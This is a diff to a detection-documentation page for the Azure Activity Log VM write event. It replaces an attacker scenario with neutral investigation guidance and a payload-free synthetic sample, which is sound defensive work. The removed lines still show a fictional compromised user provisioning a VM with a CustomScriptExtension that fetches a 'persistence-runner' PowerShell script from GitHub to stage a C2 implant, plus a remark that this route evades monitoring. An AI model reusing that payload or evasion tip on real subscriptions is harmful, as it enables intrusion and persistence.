@@ -1,34 +1,47 @@
 ---
-title: Microsoft.Compute/virtualMachines/write (CustomScriptExtension)
-description: Creates or updates an Azure VM with a Custom Script Extension, executing a script
-  on the VM at provisioning time.
-tactics:
-  - execution
-  - persistence
-techniques:
-  - T1651
-  - T1059
-  - T1546
+title: Microsoft.Compute/virtualMachines/write
+description: "Creates or updates an Azure virtual machine resource."
+tactics: []
+techniques: []
 csp: Azure
 service: Azure - Compute
 tags: ["Azure", "Compute"]
+reviewNote: "Documentation reviewed: October 5, 2026. Samples are synthetic illustrations, not captured production logs or lab-validated fixtures."
 ---
 
 ### Event
 
-Creates or updates an Azure VM with a Custom Script Extension, executing a script on the VM at provisioning time.
+This is the generic VM create/update operation. VM extensions are separate child resources, even when an ARM deployment provisions them alongside a VM. A virtualMachines/write event does not demonstrate a Custom Script Extension or script execution.
 
 ### Security Context
 
-- Command execution capabilities can be leveraged by adversaries to run arbitrary scripts and tools within the cloud environment.
+Unexpected VM changes warrant investigation, but the operation alone does not establish execution or persistence. No ATT&CK technique is assigned without more specific configuration and outcome evidence.
 
 ### Log Source
 
-Azure Activity Log
+Azure Activity Log, Administrative category, with `operationName.value: Microsoft.Compute/virtualMachines/write`. Inspect status/subStatus and related records; asynchronous acceptance is not final resource-state evidence. Request bodies are optional and export-dependent.
+
+### Key Fields
+
+| Field | Investigation value |
+| --- | --- |
+| `caller, claims, authorization` | Initiating identity and recorded authorization context; corroborate effective permissions. |
+| `resourceId, correlationId` | Target and related operation records. |
+| `status, subStatus` | Outcome and asynchronous acceptance versus completion. |
+| `properties.requestbody, httpRequest` | Configuration or command and endpoint when present; these fields are not guaranteed. |
+
+### What to Investigate
+
+1. Confirm the recorded outcome and compare actor, target, and timing with the approved workflow.
+2. Recover the actual deployment and previous/new VM configuration to distinguish creation from an update.
+3. Correlate separate [extension writes](/events/azure-microsoft-compute-virtualmachines-extensions-write/) or [Run Command](/events/azure-microsoft-compute-virtualmachines-runcommand-action/) records.
+4. Check provisioning outcome and guest evidence before attributing script execution or persistent access.
 
 ### Sample Event
 
-Adversarial. Compromised user `draco@fantasticlogs.cloud` provisions a brand-new Windows VM `vm-draco-666` in the production sub with a Windows `CustomScriptExtension` embedded in the VM's `extensionProfile` at provisioning time. The script runs as SYSTEM at first boot and stages an attacker C2 implant. Provisioning a VM-with-script in one shot is sneakier than installing an extension on an existing VM (the latter triggers `extensions/write`, which is more frequently monitored).
+**Synthetic scenario.** The sample records a VM write without a request body. The previous invalid embedded extension payload was removed; neither extension installation nor guest execution is illustrated.
+
+Exact field presence, modified-property names, payload nesting, and timestamp formatting remain unverified against captured logs. Names and illustrative identifiers do not prove intent or downstream activity.
 
 ```json
 {
@@ -60,7 +73,6 @@ Adversarial. Compromised user `draco@fantasticlogs.cloud` provisions a brand-new
     "localizedValue": "Administrative"
   },
   "eventTimestamp": "2026-04-15T22:34:08.5172938Z",
-  "id": "/subscriptions/20000000-0000-4000-8000-000000000001/resourceGroups/rg-fantasticlogs-prod/providers/Microsoft.Compute/virtualMachines/vm-draco-666/events/90000000-0000-4000-8000-000010110101/ticks/638798278485172938",
   "level": "Informational",
   "operationId": "90000000-0000-4000-8000-000010110110",
   "operationName": {
@@ -91,7 +103,6 @@ Adversarial. Compromised user `draco@fantasticlogs.cloud` provisions a brand-new
   "properties": {
     "statusCode": "Created",
     "serviceRequestId": null,
-    "requestbody": "{\"location\":\"eastus\",\"properties\":{\"hardwareProfile\":{\"vmSize\":\"Standard_D2s_v5\"},\"storageProfile\":{\"imageReference\":{\"publisher\":\"MicrosoftWindowsServer\",\"offer\":\"WindowsServer\",\"sku\":\"2022-datacenter-azure-edition\",\"version\":\"latest\"}},\"osProfile\":{\"computerName\":\"vm-draco-666\",\"adminUsername\":\"azureuser\"},\"resources\":[{\"name\":\"installerCustomScript\",\"properties\":{\"publisher\":\"Microsoft.Compute\",\"type\":\"CustomScriptExtension\",\"typeHandlerVersion\":\"1.10\",\"autoUpgradeMinorVersion\":true,\"settings\":{\"fileUris\":[\"https://raw.githubusercontent.com/draco-org/persistence-runner/main/install.ps1\"]},\"protectedSettings\":\"<redacted>\"}}]}}",
     "eventCategory": "Administrative",
     "entity": "/subscriptions/20000000-0000-4000-8000-000000000001/resourceGroups/rg-fantasticlogs-prod/providers/Microsoft.Compute/virtualMachines/vm-draco-666",
     "message": "Microsoft.Compute/virtualMachines/write",
@@ -107,3 +118,8 @@ Adversarial. Compromised user `draco@fantasticlogs.cloud` provisions a brand-new
   "identity": null
 }
 ```
+
+### Sources
+
+- [Microsoft documentation](https://learn.microsoft.com/en-us/rest/api/compute/virtual-machines/create-or-update?view=rest-compute-2026-04-01)
+- [Microsoft documentation](https://learn.microsoft.com/en-us/azure/virtual-machines/extensions/custom-script-linux)
